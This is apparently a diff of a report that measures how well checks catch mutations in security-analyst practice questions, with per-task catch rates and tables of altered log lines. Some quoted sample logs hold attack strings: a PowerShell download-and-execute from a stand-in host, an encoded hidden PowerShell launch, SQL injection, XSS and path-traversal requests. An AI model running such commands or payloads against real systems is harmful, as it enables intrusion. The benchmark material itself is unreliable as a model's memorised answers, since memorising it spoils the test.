@@ -19,9 +19,9 @@ claim visible (one of twelve spray attempts with a different source IP, a shifte
 on a row whose outcome no answer depends on): the result is still a valid PBQ, so no text-only check can flag it; they
 are counted in the raw rate only.
 
-**Load-bearing: 2001/2008 caught (99.7%).** By kind: key 100.0% (930/930); ip 100.0% (42/42); timestamp 100.0% (13/13); status – (0/0); rule – (0/0); name 100.0% (49/49); line 98.6% (137/139); evidence 98.0% (249/254); fact 100.0% (581/581).
+**Load-bearing: 1999/2006 caught (99.7%).** By kind: key 100.0% (930/930); ip 100.0% (42/42); timestamp 100.0% (13/13); status – (0/0); rule – (0/0); name 100.0% (49/49); line 98.5% (135/137); evidence 98.0% (249/254); fact 100.0% (581/581).
 
-**Raw (all mutants): 3965/5259 caught (75.4%).** By kind: key 100.0% (930/930); ip 49.7% (270/543); timestamp 83.6% (500/598); status 26.7% (24/90); rule 91.1% (82/90); name 44.5% (272/611); line 88.7% (794/895); evidence 55.6% (510/918); fact 99.8% (583/584).
+**Raw (all mutants): 3963/5259 caught (75.4%).** By kind: key 100.0% (930/930); ip 49.7% (270/543); timestamp 83.8% (501/598); status 26.7% (24/90); rule 91.1% (82/90); name 44.8% (274/611); line 88.4% (791/895); evidence 55.3% (508/918); fact 99.8% (583/584).
 
 Cells: raw caught/applied (load-bearing caught/load-bearing).
 
@@ -39,7 +39,7 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | vuln-triage | 30/30 (30/30) | – | – | – | – | 17/30 | 27/30 (1/1) | 21/30 (13/13) | 30/30 (30/30) |
 | vuln-cvss | 30/30 (30/30) | – | – | – | – | – | 25/30 (8/10) | 22/30 (22/25) | – |
 | vuln-cred | 30/30 (30/30) | – | – | – | – | 0/30 | 22/30 | 16/30 | – |
-| vuln-controls | 30/30 (30/30) | – | – | – | – | 21/21 (21/21) | 28/30 (25/25) | 24/30 (24/24) | 18/18 (18/18) |
+| vuln-controls | 30/30 (30/30) | – | – | – | – | 21/21 (21/21) | 25/30 (23/23) | 24/30 (24/24) | 18/18 (18/18) |
 | intel-attack | 30/30 (30/30) | 24/24 | – | – | – | 6/30 | 24/28 | 5/28 (2/2) | 24/24 (24/24) |
 | intel-feed | 30/30 (30/30) | 21/30 (16/16) | 30/30 | – | – | 30/30 | 30/30 (4/4) | 22/30 (10/10) | 30/30 (30/30) |
 | intel-actor | 30/30 (30/30) | – | 13/20 | – | – | 0/20 | 20/20 | 4/20 | – |
@@ -50,10 +50,10 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | fw-egress | 30/30 (30/30) | 6/30 | 28/30 | – | 30/30 | – | 28/30 (1/1) | 9/30 (1/1) | 29/29 (28/28) |
 | fw-segment | 30/30 (30/30) | 14/27 (5/5) | 9/24 | – | – | – | 21/27 (7/7) | 19/30 (4/4) | – |
 | malware-sandbox | 30/30 (30/30) | 17/30 | 24/24 | – | – | 11/30 | 24/30 | 17/30 (6/6) | 30/30 (30/30) |
-| mal-ransom | 30/30 (30/30) | 15/30 | 30/30 (3/3) | – | – | 25/30 | 29/30 (2/2) | 18/30 (8/8) | 30/30 (30/30) |
+| mal-ransom | 30/30 (30/30) | 15/30 | 30/30 (3/3) | – | – | 25/30 | 29/30 (2/2) | 16/30 (8/8) | 30/30 (30/30) |
 | mal-static | 30/30 (30/30) | – | – | – | – | 3/3 | 23/30 (4/4) | 12/30 (1/1) | – |
 | phish-headers | 30/30 (30/30) | 8/30 | 29/30 | 0/30 | – | 15/30 | 26/30 | 22/30 (20/20) | 30/30 (30/30) |
-| phish-attach | 30/30 (30/30) | – | 16/20 | – | – | 12/30 | 26/30 | 19/30 | – |
+| phish-attach | 30/30 (30/30) | – | 17/20 | – | – | 14/30 | 26/30 | 19/30 | – |
 | phish-url | 30/30 (30/30) | – | – | – | – | 0/7 | 30/30 (26/26) | 28/30 (24/24) | – |
 | web-attacks | 30/30 (30/30) | 6/30 | 29/30 | 7/30 | – | 0/20 | 27/30 | 14/30 (5/5) | 22/22 (22/22) |
 | web-remed | 30/30 (30/30) | 11/21 | – | – | – | – | 10/10 (10/10) | 19/30 (18/19) | 11/11 (11/11) |
@@ -84,20 +84,20 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | siem-auth | line | `siem-auth@5/4/3` | A:25 replaced by a copy of A:24 |
 | siem-auth | evidence | `siem-auth@5/2/1` | task tech: evidence A:6 moved to A:13 |
 | siem-auth | evidence | `siem-auth@5/3/1` | task tech: evidence A:8 moved to A:14 |
-| siem-beacon | ip | `siem-beacon@5/1/2` | A:21: 2025-09-01 11:23:31  fw-branch  172.20.4.139  172.20.4.196    9102   TCP    468        500 => 2025-09-01 11:23:31  fw-branch  172.20.4.217  172.20.4.196    9102   TCP    468        500 |
-| siem-beacon | ip | `siem-beacon@5/1/3` | A:5: 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.228  172.20.4.97     8443   TCP    1165       1282 => 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.17  172.20.4.97     8443   TCP    1165       12 |
-| siem-beacon | name | `siem-beacon@5/2/2` | B:8: 192.0.2.63                Public NTP pool server (time.example.com) => 192.0.2.63                Public NTP pool server (time.example.comx) |
-| siem-beacon | name | `siem-beacon@5/3/2` | B:8: 198.51.100.48                   Public NTP pool server (time.example.com) => 198.51.100.48                   Public NTP pool server (time.example.comx) |
-| siem-beacon | line | `siem-beacon@5/3/3` | A:7 replaced by a copy of A:8 |
-| siem-beacon | evidence | `siem-beacon@5/1/2` | task host: evidence A:20 moved to A:15 |
-| siem-beacon | evidence | `siem-beacon@5/1/3` | task signal: evidence A:27 moved to A:16 |
-| siem-dns | ip | `siem-dns@5/2/3` | A:7: 2025-07-02T13:09:52Z       dns-hq      172.20.4.212  xquqfquq                                                           A      NXDOMAIN => 2025-07-02T13:09:52Z       dns-hq      172.20.4.251  xqu |
-| siem-dns | ip | `siem-dns@5/4/3` | B:6: 192.168.50.128              WS-MKT-128 (staff workstation) => 192.168.50.167              WS-MKT-128 (staff workstation) |
-| siem-dns | name | `siem-dns@5/3/2` | A:16: 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4fc2feacc39e.diag.os-vendor.test                             A     NOERROR => 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4f |
-| siem-dns | name | `siem-dns@5/6/2` | A:19: 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd4c874af03ec526234b0f30.lookup.edr-cloud.example.net          A     NOERROR => 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd |
-| siem-dns | line | `siem-dns@5/10/2` | A:21 replaced by a copy of A:20 |
-| siem-dns | evidence | `siem-dns@5/1/2` | task host: evidence A:15 moved to A:18 |
-| siem-dns | evidence | `siem-dns@5/3/2` | task benign: evidence A:18 moved to A:14 |
+| siem-beacon | ip | `siem-beacon@6/1/2` | A:21: 2025-09-01 11:23:31  fw-branch  172.20.4.139  172.20.4.196    9102   TCP    468        500 => 2025-09-01 11:23:31  fw-branch  172.20.4.217  172.20.4.196    9102   TCP    468        500 |
+| siem-beacon | ip | `siem-beacon@6/1/3` | A:5: 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.228  172.20.4.97     8443   TCP    1165       1282 => 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.17  172.20.4.97     8443   TCP    1165       12 |
+| siem-beacon | name | `siem-beacon@6/2/2` | B:8: 192.0.2.63                Public NTP pool server (time.example.com) => 192.0.2.63                Public NTP pool server (time.example.comx) |
+| siem-beacon | name | `siem-beacon@6/3/2` | B:8: 198.51.100.48                   Public NTP pool server (time.example.com) => 198.51.100.48                   Public NTP pool server (time.example.comx) |
+| siem-beacon | line | `siem-beacon@6/3/3` | A:7 replaced by a copy of A:8 |
+| siem-beacon | evidence | `siem-beacon@6/1/2` | task host: evidence A:20 moved to A:15 |
+| siem-beacon | evidence | `siem-beacon@6/1/3` | task signal: evidence A:27 moved to A:16 |
+| siem-dns | ip | `siem-dns@6/2/3` | A:7: 2025-07-02T13:09:52Z       dns-hq      172.20.4.212  xquqfquq                                                           A      NXDOMAIN => 2025-07-02T13:09:52Z       dns-hq      172.20.4.251  xqu |
+| siem-dns | ip | `siem-dns@6/4/3` | B:6: 192.168.50.128              WS-MKT-128 (staff workstation) => 192.168.50.167              WS-MKT-128 (staff workstation) |
+| siem-dns | name | `siem-dns@6/3/2` | A:16: 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4fc2feacc39e.diag.os-vendor.test                             A     NOERROR => 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4f |
+| siem-dns | name | `siem-dns@6/6/2` | A:19: 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd4c874af03ec526234b0f30.lookup.edr-cloud.example.net          A     NOERROR => 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd |
+| siem-dns | line | `siem-dns@6/10/2` | A:21 replaced by a copy of A:20 |
+| siem-dns | evidence | `siem-dns@6/1/2` | task host: evidence A:15 moved to A:18 |
+| siem-dns | evidence | `siem-dns@6/3/2` | task benign: evidence A:18 moved to A:14 |
 | recon-nmap | name | `recon-nmap@6/1/1` | A:20: Nmap scan report for web09.corp.example (172.20.4.245) => Nmap scan report for web09.corp.examplex (172.20.4.245) |
 | recon-nmap | name | `recon-nmap@6/1/2` | B:4: sql07.corp.example  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp => sql07.corp.examplex  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp |
 | recon-nmap | evidence | `recon-nmap@6/1/1` | task insecure: evidence A:24 moved to A:1 |
@@ -111,14 +111,14 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | recon-scan | line | `recon-scan@5/7/3` | C:9 replaced by a copy of C:5 |
 | recon-scan | evidence | `recon-scan@5/1/2` | task source: evidence A:11 moved to A:21 |
 | recon-scan | evidence | `recon-scan@5/1/3` | task benign: evidence A:28 moved to A:16 |
-| recon-surface | ip | `recon-surface@5/1/1` | A:3: intranet-gw.meridianretail.example  A      203.0.113.196                          resolves  CT log       2024-05-12 => intranet-gw.meridianretail.example  A      203.0.113.235                     |
-| recon-surface | ip | `recon-surface@5/1/2` | A:10: grafana.meridianretail.example      A      203.0.113.98                           resolves  CT log       2024-11-29 => grafana.meridianretail.example      A      203.0.113.137                    |
-| recon-surface | name | `recon-surface@5/1/2` | A:3: temp-upload.meridianretail.example  A      203.0.113.100                          resolves  CT log       2024-09-08 => temp-upload.meridianretail.examplex  A      203.0.113.100                    |
-| recon-surface | name | `recon-surface@5/3/2` | A:4: dev-test.northwind-health.example     A      203.0.113.148                                  resolves  Passive DNS  2025-07-09 => dev-test.northwind-health.examplex     A      203.0.113.148        |
-| recon-surface | line | `recon-surface@5/1/1` | A:3 replaced by a copy of A:9 |
-| recon-surface | line | `recon-surface@5/1/3` | A:3 replaced by a copy of A:6 |
-| recon-surface | evidence | `recon-surface@5/3/2` | task sources: evidence A:4 moved to A:8 |
-| recon-surface | evidence | `recon-surface@5/4/1` | task authorize: evidence A:4 moved to A:9 |
+| recon-surface | ip | `recon-surface@6/1/1` | A:3: intranet-gw.meridianretail.example  A      203.0.113.196                          resolves  CT log       2024-05-12 => intranet-gw.meridianretail.example  A      203.0.113.235                     |
+| recon-surface | ip | `recon-surface@6/1/2` | A:10: grafana.meridianretail.example      A      203.0.113.98                           resolves  CT log       2024-11-29 => grafana.meridianretail.example      A      203.0.113.137                    |
+| recon-surface | name | `recon-surface@6/1/2` | A:3: temp-upload.meridianretail.example  A      203.0.113.100                          resolves  CT log       2024-09-08 => temp-upload.meridianretail.examplex  A      203.0.113.100                    |
+| recon-surface | name | `recon-surface@6/3/2` | A:4: dev-test.northwind-health.example     A      203.0.113.148                                  resolves  Passive DNS  2025-07-09 => dev-test.northwind-health.examplex     A      203.0.113.148        |
+| recon-surface | line | `recon-surface@6/1/1` | A:3 replaced by a copy of A:9 |
+| recon-surface | line | `recon-surface@6/1/3` | A:3 replaced by a copy of A:6 |
+| recon-surface | evidence | `recon-surface@6/3/2` | task sources: evidence A:4 moved to A:8 |
+| recon-surface | evidence | `recon-surface@6/4/1` | task authorize: evidence A:4 moved to A:9 |
 | win-ps | name | `win-ps@4/1/3` | A:11: 2025-11-07T10:02:16Z       WS-FIN-070  PowerShell  4104     rosa.haddad   ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://assets-relay.test/s.ps1') => 2025-11-07T10:02:16Z     |
 | win-ps | name | `win-ps@4/2/1` | A:7: 2025-02-13 13:31:53  WS-HR-014  Security    4688     yusuf.kowalski  New process: powershell.exe \| Parent: WINWORD.EXE \| Cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA |
 | win-ps | evidence | `win-ps@4/1/2` | task exec: evidence A:11 moved to A:23 |
@@ -152,20 +152,20 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | vuln-cred | line | `vuln-cred@6/2/1` | A:4 replaced by a copy of A:3 |
 | vuln-cred | evidence | `vuln-cred@6/1/2` | task falsepos: evidence B:3 moved to B:8 |
 | vuln-cred | evidence | `vuln-cred@6/2/3` | task localonly: evidence B:9 moved to B:5 |
-| vuln-controls | line | `vuln-controls@2/1/3` | C:3 replaced by a copy of C:4 |
-| vuln-controls | line | `vuln-controls@2/8/1` | C:3 replaced by a copy of C:4 |
-| vuln-controls | evidence | `vuln-controls@2/2/2` | task interim: evidence C:2 moved to C:4 |
-| vuln-controls | evidence | `vuln-controls@2/4/1` | task interimfn: evidence C:3 moved to C:4 |
+| vuln-controls | line | `vuln-controls@3/3/3` | C:3 replaced by a copy of C:4 |
+| vuln-controls | line | `vuln-controls@3/8/1` | C:3 replaced by a copy of C:4 |
+| vuln-controls | evidence | `vuln-controls@3/2/2` | task interim: evidence C:2 moved to C:4 |
+| vuln-controls | evidence | `vuln-controls@3/4/1` | task interimfn: evidence C:3 moved to C:4 |
 | intel-attack | name | `intel-attack@6/1/1` | A:3: 2025-04-21 16:32  Word launched hidden PowerShell that downloaded a script from files-share.example => 2025-04-21 16:32  Word launched hidden PowerShell that downloaded a script from files-share. |
 | intel-attack | name | `intel-attack@6/1/2` | A:6: 2025-04-21 18:19  An unsigned process read the memory of lsass.exe on the workstation => 2025-04-21 18:19  An unsigned process read the memory of lsass.exex on the workstation |
 | intel-attack | line | `intel-attack@6/2/3` | A:5 replaced by a copy of A:7 |
 | intel-attack | line | `intel-attack@6/4/3` | A:3 replaced by a copy of A:7 |
 | intel-attack | evidence | `intel-attack@6/1/2` | task tactic: evidence A:6 moved to A:4 |
 | intel-attack | evidence | `intel-attack@6/1/3` | task ioc: evidence B:6 moved to B:5 |
-| intel-feed | ip | `intel-feed@6/1/2` | B:10: 2025-10-01T13:45:10Z proxy01 client=WS-FIN-039 CONNECT 203.0.113.237:443 status=200 => 2025-10-01T13:45:10Z proxy01 client=WS-FIN-039 CONNECT 203.0.113.26:443 status=200 |
-| intel-feed | ip | `intel-feed@6/4/3` | B:14: 2025-05-22T17:25:11Z proxy01 client=WS-MKT-025 CONNECT 203.0.113.164:443 status=200 => 2025-05-22T17:25:11Z proxy01 client=WS-MKT-025 CONNECT 203.0.113.203:443 status=200 |
-| intel-feed | evidence | `intel-feed@6/2/1` | task host: evidence B:6 moved to B:2 |
-| intel-feed | evidence | `intel-feed@6/4/1` | task host: evidence B:9 moved to B:4 |
+| intel-feed | ip | `intel-feed@7/1/2` | B:10: 2025-10-01T13:45:10Z proxy01 client=WS-FIN-039 CONNECT 203.0.113.237:443 status=200 => 2025-10-01T13:45:10Z proxy01 client=WS-FIN-039 CONNECT 203.0.113.26:443 status=200 |
+| intel-feed | ip | `intel-feed@7/4/3` | B:14: 2025-05-22T17:25:11Z proxy01 client=WS-MKT-025 CONNECT 203.0.113.164:443 status=200 => 2025-05-22T17:25:11Z proxy01 client=WS-MKT-025 CONNECT 203.0.113.203:443 status=200 |
+| intel-feed | evidence | `intel-feed@7/2/1` | task host: evidence B:6 moved to B:2 |
+| intel-feed | evidence | `intel-feed@7/4/1` | task host: evidence B:9 moved to B:4 |
 | intel-actor | timestamp | `intel-actor@5/1/2` | B:6: 2025-09-16T14:48:13Z  HQ      amara.nguyen    Sales manager           Stopped the DLP agent service on their laptop                      - => 2025-09-16T17:48:13Z  HQ      amara.nguyen    Sales m |
 | intel-actor | timestamp | `intel-actor@5/2/1` | B:3: 2025-02-09T22:29:25Z  HQ      wen.petrov      Design engineer      Downloaded 12 GB of design files; resignation submitted last week  - => 2025-02-09T04:29:25Z  HQ      wen.petrov      Design eng |
 | intel-actor | name | `intel-actor@5/1/1` | B:5: 2025-09-16T14:48:13Z  HQ      amara.nguyen    Sales manager         Stopped the DLP agent service on their laptop          - => 2025-09-16T14:48:13Z  HQ      amara.nguyenx    Sales manager        |
@@ -210,14 +210,14 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | fw-egress | line | `fw-egress@5/10/3` | B:7 replaced by a copy of B:6 |
 | fw-egress | evidence | `fw-egress@5/1/2` | task violations: evidence B:15 moved to B:16 |
 | fw-egress | evidence | `fw-egress@5/1/3` | task dns: evidence C:4 moved to C:3 |
-| fw-segment | ip | `fw-segment@5/1/2` | C:8: 2025-02-27T16:14:38Z  10.41.74.172     10.41.71.229   TCP 3389  17 => 2025-02-27T16:14:38Z  10.41.74.211     10.41.71.229   TCP 3389  17 |
-| fw-segment | ip | `fw-segment@5/1/3` | C:6: 2025-02-26T14:47:14Z       10.41.41.6       172.16.95.136   UDP 161   215 => 2025-02-26T14:47:14Z       10.41.41.45       172.16.95.136   UDP 161   215 |
-| fw-segment | timestamp | `fw-segment@5/1/1` | C:6: 2025-03-02T02:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 => 2025-03-02T09:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 |
-| fw-segment | timestamp | `fw-segment@5/1/3` | C:7: 2025-02-27T16:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 => 2025-02-27T00:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 |
-| fw-segment | line | `fw-segment@5/1/1` | C:4 replaced by a copy of C:5 |
-| fw-segment | line | `fw-segment@5/2/2` | A:4 replaced by a copy of A:8 |
-| fw-segment | evidence | `fw-segment@5/1/3` | task eastwest: evidence A:4 moved to A:5 |
-| fw-segment | evidence | `fw-segment@5/2/1` | task flows: evidence B:4 moved to B:2 |
+| fw-segment | ip | `fw-segment@6/1/2` | C:8: 2025-02-27T16:14:38Z  10.41.74.172     10.41.71.229   TCP 3389  17 => 2025-02-27T16:14:38Z  10.41.74.211     10.41.71.229   TCP 3389  17 |
+| fw-segment | ip | `fw-segment@6/1/3` | C:6: 2025-02-26T14:47:14Z       10.41.41.6       172.16.95.136   UDP 161   215 => 2025-02-26T14:47:14Z       10.41.41.45       172.16.95.136   UDP 161   215 |
+| fw-segment | timestamp | `fw-segment@6/1/1` | C:6: 2025-03-02T02:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 => 2025-03-02T09:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 |
+| fw-segment | timestamp | `fw-segment@6/1/3` | C:7: 2025-02-27T16:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 => 2025-02-27T00:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 |
+| fw-segment | line | `fw-segment@6/1/1` | C:4 replaced by a copy of C:5 |
+| fw-segment | line | `fw-segment@6/2/2` | A:4 replaced by a copy of A:8 |
+| fw-segment | evidence | `fw-segment@6/1/3` | task eastwest: evidence A:4 moved to A:5 |
+| fw-segment | evidence | `fw-segment@6/2/1` | task flows: evidence B:4 moved to B:2 |
 | malware-sandbox | ip | `malware-sandbox@4/1/3` | B:8: 2025-12-22 11:10:04 client 172.20.4.171 (WS-HR-171) query A pay-share.invalid => 2025-12-22 11:10:04 client 172.20.4.210 (WS-HR-171) query A pay-share.invalid |
 | malware-sandbox | ip | `malware-sandbox@4/2/2` | B:3: 2025-11-26 11:29:03 client 172.20.4.99 (WS-FIN-099) query A share-check.test => 2025-11-26 11:29:03 client 172.20.4.138 (WS-FIN-099) query A share-check.test |
 | malware-sandbox | name | `malware-sandbox@4/1/2` | A:8: Created C:\Users\Public\syncagent.exe (SHA256 6c031b7c68ca9049a7889fdf326a15c9ed4894d1017c9937736719eeadcdfe25) => Created C:\Users\Public\syncagent.exex (SHA256 6c031b7c68ca9049a7889fdf326a15c9e |
@@ -226,13 +226,13 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | malware-sandbox | line | `malware-sandbox@4/5/3` | A:8 replaced by a copy of A:19 |
 | malware-sandbox | evidence | `malware-sandbox@4/1/1` | task ioc: evidence A:12 moved to A:1 |
 | malware-sandbox | evidence | `malware-sandbox@4/1/2` | task type: evidence A:17 moved to A:18 |
-| mal-ransom | ip | `mal-ransom@5/1/1` | A:11: 2025-09-01T11:07:50Z  172.20.4.139  tariq.nguyen  CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt => 2025-09-01T11:07:50Z  172.20.4.217  tariq.nguyen  CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt |
-| mal-ransom | ip | `mal-ransom@5/1/3` | A:10: 2025-09-01T11:05:20Z  172.20.4.5    svc_archive      RENAME  \\FS01\Legal\old\plan_b.docx -> \Archive\2023\plan_b.docx.bak => 2025-09-01T11:05:20Z  172.20.4.44    svc_archive      RENAME  \\FS01 |
-| mal-ransom | name | `mal-ransom@5/2/1` | A:5: 2025-08-05T12:47:32Z  172.20.4.99   amara.tanaka  RENAME  \\FS01\Projects\Alpha\tender.pdf -> \Projects\Archive-Alpha\tender.pdf => 2025-08-05T12:47:32Z  172.20.4.99   amara.tanakax  RENAME  \\FS |
-| mal-ransom | name | `mal-ransom@5/6/3` | A:18: 2025-02-11T13:29:57Z  172.20.4.96   rosa.okafor    RENAME  \\FS01\Projects\Alpha\budget_2025.xlsx -> \Projects\Archive-Alpha\budget_2025.xlsx => 2025-02-11T13:29:57Z  172.20.4.96   rosa.okaforx  |
-| mal-ransom | line | `mal-ransom@5/2/1` | B:3 replaced by a copy of B:4 |
-| mal-ransom | evidence | `mal-ransom@5/1/2` | task source: evidence A:19 moved to A:10 |
-| mal-ransom | evidence | `mal-ransom@5/2/1` | task account: evidence B:3 moved to B:5 |
+| mal-ransom | ip | `mal-ransom@6/1/1` | A:11: 2025-09-01T11:07:50Z  172.20.4.139  tariq.nguyen     CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt => 2025-09-01T11:07:50Z  172.20.4.217  tariq.nguyen     CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt |
+| mal-ransom | ip | `mal-ransom@6/1/3` | A:5: 2025-09-01T09:51:31Z  172.20.4.228  zoe.kowalski  RENAME  \\FS01\Projects\Alpha\plan_b.docx -> \Projects\Archive-Alpha\plan_b.docx => 2025-09-01T09:51:31Z  172.20.4.17  zoe.kowalski  RENAME  \\FS |
+| mal-ransom | name | `mal-ransom@6/2/1` | A:5: 2025-08-05T12:47:32Z  172.20.4.99   amara.tanaka  RENAME  \\FS01\Projects\Alpha\tender.pdf -> \Projects\Archive-Alpha\tender.pdf => 2025-08-05T12:47:32Z  172.20.4.99   amara.tanakax  RENAME  \\FS |
+| mal-ransom | name | `mal-ransom@6/6/3` | A:6: 2025-02-11T13:00:13Z  172.20.4.5    svc_archive     RENAME  \\FS01\Sales\old\roadmap.pptx -> \Archive\2023\roadmap.pptx.bak => 2025-02-11T13:00:13Z  172.20.4.5    svc_archive     RENAME  \\FS01\S |
+| mal-ransom | line | `mal-ransom@6/2/1` | B:3 replaced by a copy of B:4 |
+| mal-ransom | evidence | `mal-ransom@6/1/2` | task source: evidence A:18 moved to A:20 |
+| mal-ransom | evidence | `mal-ransom@6/2/1` | task account: evidence B:3 moved to B:5 |
 | mal-static | line | `mal-static@5/2/3` | B:5 replaced by a copy of B:15 |
 | mal-static | line | `mal-static@5/4/2` | B:3 replaced by a copy of B:8 |
 | mal-static | evidence | `mal-static@5/1/2` | task disguised: evidence A:4 moved to A:6 |
@@ -248,29 +248,29 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | phish-headers | line | `phish-headers@8/3/3` | B:6 replaced by a copy of B:7 |
 | phish-headers | evidence | `phish-headers@8/1/1` | task dmarc: evidence A:6 moved to A:1 |
 | phish-headers | evidence | `phish-headers@8/1/3` | task classify: evidence B:7 moved to B:6 |
-| phish-attach | timestamp | `phish-attach@5/1/2` | A:8: 2025-11-19T16:45:23Z  finance.ops@meridianretail.example  wen.castillo@meridianretail.example  You have a secure message  Secure_Message.xlsm => 2025-11-19T21:45:23Z  finance.ops@meridianretail.e |
-| phish-attach | timestamp | `phish-attach@5/2/3` | A:10: 2025-07-22T19:41:30Z       claims@login-center.example         zoe.brennan@meridianretail.example   Payment details                   Payment_Details.zip => 2025-07-22T23:41:30Z       claims@log |
-| phish-attach | name | `phish-attach@5/1/1` | B:6: Statement_Q3.docm    DOCM, unsigned VBA macro with AutoOpen launching powershell.exe => Statement_Q3.docm    DOCM, unsigned VBA macro with AutoOpen launching powershell.exex |
-| phish-attach | name | `phish-attach@5/1/2` | C:4: claims@portal-host.test             Encrypted claims archives; the password is agreed by phone, never sent by email => claims@portal-host.testx             Encrypted claims archives; the password |
-| phish-attach | line | `phish-attach@5/2/1` | C:4 replaced by a copy of C:3 |
-| phish-attach | line | `phish-attach@5/5/2` | C:4 replaced by a copy of C:5 |
-| phish-attach | evidence | `phish-attach@5/1/2` | task malicious: evidence B:8 moved to B:7 |
-| phish-attach | evidence | `phish-attach@5/1/3` | task control: evidence B:9 moved to B:2 |
-| phish-url | name | `phish-url@6/3/3` | A:5: L-3   (company logo image)                        https://northwind-health.cdnvendor.test/assets/logo.png => L-3   (company logo image)                        https://northwind-health.cdnvendor.t |
-| phish-url | name | `phish-url@6/4/2` | A:4: L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/assets/logo.png => L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/ |
-| phish-url | evidence | `phish-url@6/4/1` | task handle: evidence A:6 moved to A:5 |
-| phish-url | evidence | `phish-url@6/9/1` | task handle: evidence A:3 moved to A:4 |
-| web-attacks | ip | `web-attacks@4/1/1` | A:5: 192.0.2.183 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php?id=7%27%20OR%20%271%27=%271 HTTP/1.1" 403 199 "-" "sqlmap/1.7.2" => 192.0.2.222 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php |
-| web-attacks | ip | `web-attacks@4/1/2` | A:5: 192.0.2.183 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php?id=7%27%20OR%20%271%27=%271 HTTP/1.1" 403 199 "-" "sqlmap/1.7.2" => 192.0.2.222 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php |
-| web-attacks | timestamp | `web-attacks@4/3/1` | A:9: 203.0.113.203 - - [27/Oct/2025:15:49:58 +0000] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 200 1887 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" => 203.0.113.203 - - [27/Oct/2025: |
-| web-attacks | status | `web-attacks@4/1/1` | A:4: 192.0.2.183 - - [19/Feb/2025:15:33:09 +0000] "GET /products.php?id=7%27 HTTP/1.1" 500 622 "-" "sqlmap/1.7.2" => 192.0.2.183 - - [19/Feb/2025:15:33:09 +0000] "GET /products.php?id=7%27 HTTP/1.1" 2 |
-| web-attacks | status | `web-attacks@4/1/2` | A:9: 203.0.113.90 - - [19/Feb/2025:15:34:48 +0000] "GET /search?q=%22%3E%3Cimg%20src=x%20onerror=alert(1)%3E HTTP/1.1" 200 3171 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 13_5)" => 203.0.113.90 - - [ |
-| web-attacks | name | `web-attacks@4/1/1` | B:6: Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.php => Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.phpx |
-| web-attacks | name | `web-attacks@4/1/2` | B:6: Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.php => Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.phpx |
-| web-attacks | line | `web-attacks@4/3/3` | B:6 replaced by a copy of B:3 |
-| web-attacks | line | `web-attacks@4/8/1` | B:6 replaced by a copy of B:4 |
-| web-attacks | evidence | `web-attacks@4/1/1` | task classify: evidence A:7 moved to A:1 |
-| web-attacks | evidence | `web-attacks@4/1/3` | task sources: evidence A:15 moved to A:7 |
+| phish-attach | timestamp | `phish-attach@6/2/3` | A:10: 2025-11-26T15:59:21Z       tickets@files-relay.invalid         omar.ibrahim@meridianretail.example  Your e-ticket                   E-Ticket.html => 2025-11-26T19:59:21Z       tickets@files-rela |
+| phish-attach | timestamp | `phish-attach@6/5/2` | A:8: 2025-04-25T13:30:45Z  finance.ops@pinecrest-edu.example  viktor.novak@pinecrest-edu.example   Shipment documents                    Shipment_Docs.docm => 2025-04-25T17:30:45Z  finance.ops@pinecre |
+| phish-attach | name | `phish-attach@6/1/1` | B:6: Bonus_Schedule.docm  DOCM, unsigned VBA macro with AutoOpen launching powershell.exe => Bonus_Schedule.docm  DOCM, unsigned VBA macro with AutoOpen launching powershell.exex |
+| phish-attach | name | `phish-attach@6/2/1` | C:4: claims@login-center.example         Encrypted claims archives; the password is agreed by phone, never sent by email => claims@login-center.examplex         Encrypted claims archives; the password |
+| phish-attach | line | `phish-attach@6/2/1` | C:4 replaced by a copy of C:3 |
+| phish-attach | line | `phish-attach@6/5/2` | C:4 replaced by a copy of C:5 |
